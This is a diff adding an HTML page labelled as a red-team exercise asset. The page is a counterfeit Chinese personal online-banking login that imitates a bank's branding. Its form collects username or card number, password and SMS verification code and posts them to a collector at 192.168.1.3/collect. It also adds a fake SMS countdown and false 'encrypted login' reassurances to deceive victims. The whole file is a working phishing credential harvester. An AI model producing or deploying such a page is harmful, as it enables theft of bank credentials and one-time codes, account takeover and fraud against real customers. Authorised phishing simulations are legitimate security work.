@@ -1,0 +1,199 @@
+<!DOCTYPE html>
+<!--
+  ============================================================
+  红队演练资产 · 仿冒网银登录页（与 email-template.html / collector.py 配套）
+  - 表单 POST http://192.168.1.3/collect（collector.py 收数据）
+  - 提交后由 collector 302 跳转 /maintenance（“系统升级中”占位页）
+  - “获取验证码”为纯前端假倒计时，不发送任何真实短信
+  - 仅限本次演练使用，演练后随三件套一并销毁
+  ============================================================
+-->
+<html lang="zh-CN">
+<head>
+<meta charset="UTF-8">
+<meta name="viewport" content="width=device-width, initial-scale=1.0">
+<title>个人网上银行登录</title>
+<style>
+  * { margin:0; padding:0; box-sizing:border-box; }
+  body {
+    font-family:'Microsoft YaHei','PingFang SC',Arial,sans-serif;
+    background:#f4f5f7;
+    min-height:100vh;
+  }
+  .topbar {
+    background:#c7000b;
+    height:56px;
+    display:flex;
+    align-items:center;
+    padding:0 32px;
+    color:#fff;
+  }
+  .topbar .logo {
+    font-size:18px;
+    font-weight:bold;
+    letter-spacing:2px;
+  }
+  .topbar .hotline { margin-left:auto; font-size:12px; opacity:.85; }
+  .wrap {
+    max-width:960px;
+    margin:40px auto;
+    display:flex;
+    gap:24px;
+    padding:0 16px;
+  }
+  .notice {
+    flex:1;
+    background:#fff;
+    border-radius:8px;
+    padding:28px;
+    font-size:13px;
+    color:#666;
+    line-height:2;
+  }
+  .notice h3 { color:#c7000b; font-size:16px; margin-bottom:12px; }
+  .panel {
+    width:380px;
+    background:#fff;
+    border-radius:8px;
+    box-shadow:0 2px 12px rgba(0,0,0,.08);
+    overflow:hidden;
+  }
+  .panel .tabs {
+    display:flex;
+    border-bottom:1px solid #eee;
+  }
+  .panel .tabs div {
+    flex:1;
+    text-align:center;
+    padding:14px 0;
+    font-size:14px;
+    color:#999;
+  }
+  .panel .tabs .active {
+    color:#c7000b;
+    font-weight:bold;
+    border-bottom:2px solid #c7000b;
+  }
+  form { padding:28px 32px 32px; }
+  .field { margin-bottom:18px; }
+  .field label {
+    display:block;
+    font-size:13px;
+    color:#666;
+    margin-bottom:6px;
+  }
+  .field input {
+    width:100%;
+    height:42px;
+    border:1px solid #ddd;
+    border-radius:4px;
+    padding:0 12px;
+    font-size:14px;
+    outline:none;
+  }
+  .field input:focus { border-color:#c7000b; }
+  .field .tip { font-size:12px; color:#999; margin-top:4px; }
+  .sms-row { display:flex; gap:10px; }
+  .sms-row input { flex:1; }
+  .sms-row button {
+    width:104px;
+    border:1px solid #c7000b;
+    background:#fff2f2;
+    color:#c7000b;
+    border-radius:4px;
+    font-size:13px;
+    cursor:pointer;
+  }
+  .btn {
+    width:100%;
+    height:44px;
+    background:#c7000b;
+    color:#fff;
+    border:none;
+    border-radius:4px;
+    font-size:16px;
+    font-weight:bold;
+    cursor:pointer;
+    margin-top:6px;
+  }
+  .btn:hover { background:#a80009; }
+  .safe-line {
+    margin-top:18px;
+    font-size:12px;
+    color:#aaa;
+    text-align:center;
+  }
+</style>
+</head>
+<body>
+
+<div class="topbar">
+  <span class="logo">BANK_LOGO 个人网银</span>
+  <span class="hotline">全国统一客服热线：95XXX</span>
+</div>
+
+<div class="wrap">
+
+  <div class="notice">
+    <h3>安全提示</h3>
+    <p>· 请确认浏览器地址栏以 https 开头且证书有效。<br>
+       · 我行工作人员绝不会通过电话或短信索要您的短信验证码。<br>
+       · 登录异常时请立即修改密码并联系客服。<br>
+       · 建议使用 USB Key / 一次性密码提升交易安全等级。</p>
+  </div>
+
+  <div class="panel">
+    <div class="tabs">
+      <div class="active">密码登录</div>
+      <div>扫码登录</div>
+    </div>
+    <!-- 演练收集点：action 指向 collector.py 的 /collect，提交后 302 -> /maintenance -->
+    <form id="loginForm" action="http://192.168.1.3/collect" method="POST">
+      <div class="field">
+        <label for="username">用户名 / 卡号</label>
+        <input type="text" id="username" name="username" autocomplete="off"
+               placeholder="请输入用户名或银行卡号" required>
+      </div>
+      <div class="field">
+        <label for="password">登录密码</label>
+        <input type="password" id="password" name="password" autocomplete="off"
+               placeholder="请输入登录密码" required>
+      </div>
+      <div class="field">
+        <label for="sms_code">短信验证码</label>
+        <div class="sms-row">
+          <input type="text" id="sms_code" name="sms_code" maxlength="6" inputmode="numeric"
+                 autocomplete="off" placeholder="6 位短信验证码" required>
+          <button type="button" id="btnSms" onclick="fakeSmsCountdown()">获取验证码</button>
+        </div>
+        <div class="tip">本次登录需二次验证，验证码已发送至您预留的手机。</div>
+      </div>
+      <button class="btn" type="submit">登 录</button>
+      <div class="safe-line">安全键盘已启用 · 本次登录已加密保护</div>
+    </form>
+  </div>
+
+</div>
+
+<script>
+  // 演练用假倒计时：仅改变按钮文案，不发送任何请求
+  function fakeSmsCountdown() {
+    var btn = document.getElementById("btnSms");
+    if (btn.disabled) return;
+    var left = 60;
+    btn.disabled = true;
+    var t = setInterval(function () {
+      btn.textContent = "已发送(" + left + "s)";
+      if (--left < 0) { clearInterval(t); btn.disabled = false; btn.textContent = "重新获取"; }
+    }, 1000);
+  }
+  // 空值兜底（required 属性失效的旧浏览器）
+  document.getElementById("loginForm").addEventListener("submit", function (e) {
+    var u = document.getElementById("username").value.trim();
+    var p = document.getElementById("password").value;
+    var s = document.getElementById("sms_code").value.trim();
+    if (!u || !p || !s) { e.preventDefault(); alert("请完整填写用户名、密码与短信验证码"); }
+  });
+</script>
+</body>
+</html>
